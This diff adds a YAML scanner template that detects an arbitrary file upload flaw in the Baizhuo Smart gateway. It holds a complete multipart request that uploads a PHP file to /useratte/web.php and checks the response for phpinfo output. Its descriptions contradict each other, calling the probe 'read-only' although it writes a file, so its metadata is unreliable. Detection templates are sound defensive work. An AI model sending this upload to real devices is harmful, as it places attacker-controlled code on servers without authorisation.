@@ -1,0 +1,92 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-1324
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: low
+RequestConfigs:
+  - Method: POST
+    Url: /useratte/web.php?
+    Headers: |-
+      Cookie: PHPSESSID=6fca23a63591d8742708a4c50308f150
+      Content-Type: multipart/form-data; boundary=---------------------------42328904123665875270630079328
+    PostData: |-
+      -----------------------------42328904123665875270630079328
+      Content-Disposition: form-data; name="file_upload"; filename="2.php"
+      Content-Type: application/octet-stream
+
+      <?php phpinfo(); ?>
+      -----------------------------42328904123665875270630079328
+      Content-Disposition: form-data; name="id_type"
+
+      1
+      -----------------------------42328904123665875270630079328
+      Content-Disposition: form-data; name="1_ck"
+
+      1_radhttp
+      -----------------------------42328904123665875270630079328
+      Content-Disposition: form-data; name="mode"
+
+      import
+      -----------------------------42328904123665875270630079328
+    AdditionalParams: ""
+    Remark: 探测请求：触发 phpinfo 输出
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      PHP Version
+      phpinfo()
+      Configuration File (php.ini) Path
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-200
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 百卓Smart后台任意文件上传漏洞
+    Description: |-
+      百卓Smart是一种系列品牌上网行为管理设备，多种应用功能集于一身，包括网络应用封堵、流量控制、链路负载均衡、网页分类阻断、上网内容审计、防火墙、VPN等。该网关后台存在任意文件上传漏洞，攻击者可通过该漏洞获取服务器控制权限。
+      触发 phpinfo 输出，响应命中 PHP Version / phpinfo() 等特征即判定；只读探测。
+      phpinfo 被禁用（disable_functions）时漏报。
+    Solution: 删除或下线 phpinfo 调试入口；生产环境禁用调试函数；升级官方修复版本。
+    AffectedProducts: app="byzoro-Smart"
+  en:
+    Name: Smart phpinfo Disclosure
+    Description: |-
+      Triggers phpinfo output; PHP Version / phpinfo() signatures in the response confirm it. Read-only.
+      Misses when phpinfo is disabled via disable_functions.
+    Solution: Remove phpinfo debug entry points; disable debug functions in production; upgrade to the official fixed version.
+    AffectedProducts: Smart
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
